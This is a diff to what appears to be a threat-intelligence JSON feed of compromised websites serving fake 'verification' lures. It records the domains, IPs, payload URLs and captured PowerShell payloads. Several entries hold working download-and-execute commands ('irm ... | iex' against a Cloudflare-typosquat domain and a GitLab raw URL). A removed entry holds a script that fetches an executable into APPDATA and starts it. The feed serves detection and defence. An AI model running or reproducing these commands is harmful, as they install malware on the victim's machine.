@@ -1,5 +1,68 @@
 [
   {
+    "UrlDomain": "lcinform.fr",
+    "DeliveryUrl": [
+      "cloflare-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://cloflare-codes.beer/374ccd64802eab8e"
+    ],
+    "IP": [
+      "54.36.91.62"
+    ],
+    "Related": [],
+    "Payload": "irm 'cloflare-codes.beer/374ccd64802eab8e'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://cloflare-codes.beer/374ccd64802eab8e"
+    ],
+    "ReportId": "cmxgymrn304970oml0v37x6ub",
+    "ScannedAt": "2026-12-10T02:50:55.034000+00:00"
+  },
+  {
+    "UrlDomain": "parcelasenchile.cl",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "IP": [
+      "162.241.61.254"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "ReportId": "cmxgym7ja047q0oml1n3pmgml",
+    "ScannedAt": "2026-12-10T02:50:28.964000+00:00"
+  },
+  {
+    "UrlDomain": "apartmanineum.asabanka.ba",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "IP": [
+      "195.130.35.141"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/roza-1984y/74d-4be4-b0d5-a0fc13b1d9cb/-/raw/main/211-f57e0ad1e36b"
+    ],
+    "ReportId": "cmxgylygk04720omla3hbw4qf",
+    "ScannedAt": "2026-12-10T02:50:17.206000+00:00"
+  },
+  {
     "UrlDomain": "siebercomputerconsulting.com",
     "DeliveryUrl": [
       "ter.megerebete.click",
@@ -15928,29 +15991,5 @@
     ],
     "ReportId": "cmx443r740e5k0oml5c2gq4q5",
     "ScannedAt": "2026-12-01T03:03:05.376000+00:00"
-  },
-  {
-    "UrlDomain": "www.jefferson.edu.pl",
-    "DeliveryUrl": [
-      "woodland-furniture.com"
-    ],
-    "PayloadUrl": [
-      "https://woodland-furniture.com"
-    ],
-    "IP": [
-      "185.238.74.149"
-    ],
-    "Related": [
-      {
-        "Value": "iture.com",
-        "Type": "Discovered"
-      }
-    ],
-    "Payload": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"https://woodland-furniture[.]com\"; if (Test-Path $p) { Start-Process $p }; exit",
-    "ResolvedDownloadUrl": [
-      "https://woodland-furniture.com"
-    ],
-    "ReportId": "cmx43ytie0e0l0omlok1sk4lg",
-    "ScannedAt": "2026-12-01T02:59:15.124000+00:00"
   }
 ]
